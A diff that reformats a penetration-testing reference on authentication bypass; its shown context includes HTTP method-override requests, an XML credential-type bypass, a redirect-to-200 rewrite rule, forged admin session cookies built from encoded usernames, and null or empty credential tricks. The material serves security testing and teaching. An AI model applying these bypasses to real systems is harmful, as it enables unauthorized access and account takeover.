@@ -87,7 +87,7 @@ GET /admin/disable-2fa?_method=POST HTTP/1.1
 ```
 
 | Vector | Example |
-| --------|---------|
+| -------- | --------- |
 | `X-HTTP-Method-Override` | `X-HTTP-Method-Override: GET` |
 | `X-Method-Override` | `X-Method-Override: DELETE` |
 | `_method` query param | `?_method=PUT` |
@@ -141,6 +141,7 @@ echo "eyJ..." | cut -d. -f2 | base64 -d | python3 -m json.tool | grep -E '"aud"|
 Apps using XML-based authentication w/ `type` attribute on credential field may bypass password verification when `type` is set to `0` (null) w/ empty credential value.
 
 **Original (base64-decoded):**
+
 ```xml
 <request>
     <alias>username</alias>
@@ -149,6 +150,7 @@ Apps using XML-based authentication w/ `type` attribute on credential field may 
 ```
 
 **Bypass:**
+
 ```xml
 <request>
     <alias>target_username</alias>
@@ -165,6 +167,7 @@ Re-encode to base64 and send as request body. Also test `type="null"`, `type=""`
 When server renders full authenticated page in response body before issuing 302 redirect, changing status code to 200 bypasses redirect-based authentication gate.
 
 **Caido Match & Replace Rules:**
+
 ```
 Match type: Response header
 Match: HTTP/1.1 302 Found
@@ -318,12 +321,14 @@ Enterprise email security gateways (Proofpoint, Mimecast, Symantec, Microsoft De
 Session cookies embedding username in simple, reversible encoding (e.g., UTF-16LE) w/o cryptographic integrity protection can be reverse-engineered by creating multiple test accounts and comparing cookie bytes.
 
 **Step 1: Compare cookies across accounts:**
+
 ```
 Account "test1":  010243E8A7DE54B7D908...0005 7400 6500 7300 7400 3100 00012F00FF
 Account "test2":  010284E4333B55B7D908...0005 7400 6500 7300 7400 3200 00012F00FF
 ```
 
 **Step 2: Map character encoding (UTF-16LE):**
+
 ```
 a = 6100,  d = 6400,  i = 6900,  m = 6D00,  n = 6E00
 t = 7400,  e = 6500,  s = 7300,  1 = 3100,  2 = 3200
@@ -332,6 +337,7 @@ t = 7400,  e = 6500,  s = 7300,  1 = 3100,  2 = 3200
 Cookie structure: `[2-byte prefix][~16-byte session][1-byte length][encoded username][4-byte suffix]`
 
 **Step 3: Construct Admin Cookie:**
+
 ```
 "admin" = 6100 6400 6D00 6900 6E00  (5 chars, length byte = 05)
 
@@ -340,6 +346,7 @@ Crafted cookie:
 ```
 
 **Step 4: Test Prefix Byte Variations:**
+
 ```
 # If 0102 returns error, try 0100:
 0100 [session bytes] 0005 6100 6400 6D00 6900 6E00 00012F00FF
@@ -374,6 +381,7 @@ POST /rooms/2/2-/messages
 Test credentials: `{id}-`, `{id}-null`, `{id}-undefined`
 
 **Vulnerable code patterns:**
+
 ```javascript
 if (!name || user.name == name) { grantAccess(); }  // empty string bypass
 // WHERE email = ? AND name = ?  — NULL matches records w/ empty name field
@@ -415,7 +423,7 @@ FirstName=Attacker&LastName=Name&EmailAddress=victim@example.com&Password=...
 ## Summary Table
 
 | Technique | Primary Vector | Auth Layer Bypassed |
-|-----------|---------------|---------------------|
+| ----------- | --------------- | --------------------- |
 | Nacos User-Agent bypass | Header spoofing | Service authentication |
 | Refresh token missing auth | Missing header check | Token issuance |
 | JSON NoSQL `$ne` injection | Operator injection | Password verification |
